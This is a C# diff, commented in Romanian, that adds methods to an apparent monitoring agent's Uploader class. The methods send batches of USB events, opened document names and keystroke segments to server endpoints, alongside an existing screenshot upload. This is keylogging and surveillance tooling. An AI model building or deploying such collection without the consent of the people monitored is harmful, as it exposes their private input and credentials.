@@ -52,6 +52,42 @@ public sealed class Uploader
         catch (Exception ex) when (ex is HttpRequestException or TaskCanceledException or System.Text.Json.JsonException) { return null; }
     }
 
+    /// <summary>Trimite evenimente USB; true dacă serverul le-a primit.</summary>
+    public async Task<bool> SendUsbAsync(IReadOnlyList<UsbEventDto> batch, CancellationToken ct = default)
+    {
+        if (batch.Count == 0) return true;
+        try
+        {
+            using var res = await _http.PostAsJsonAsync("api/agent/usb", batch, ct);
+            return res.IsSuccessStatusCode;
+        }
+        catch (Exception ex) when (ex is HttpRequestException or TaskCanceledException) { return false; }
+    }
+
+    /// <summary>Trimite numele documentelor deschise; true dacă serverul le-a primit.</summary>
+    public async Task<bool> SendFilesAsync(IReadOnlyList<OpenFileDto> batch, CancellationToken ct = default)
+    {
+        if (batch.Count == 0) return true;
+        try
+        {
+            using var res = await _http.PostAsJsonAsync("api/agent/files", batch, ct);
+            return res.IsSuccessStatusCode;
+        }
+        catch (Exception ex) when (ex is HttpRequestException or TaskCanceledException) { return false; }
+    }
+
+    /// <summary>Trimite segmentele de taste; true dacă serverul le-a primit.</summary>
+    public async Task<bool> SendKeysAsync(IReadOnlyList<KeystrokeDto> batch, CancellationToken ct = default)
+    {
+        if (batch.Count == 0) return true;
+        try
+        {
+            using var res = await _http.PostAsJsonAsync("api/agent/keys", batch, ct);
+            return res.IsSuccessStatusCode;
+        }
+        catch (Exception ex) when (ex is HttpRequestException or TaskCanceledException) { return false; }
+    }
+
     public async Task<bool> UploadScreenshotAsync(byte[] jpeg, CancellationToken ct = default)
     {
         using var form = new MultipartFormDataContent { { new ByteArrayContent(jpeg), "file", "screenshot.jpg" } };
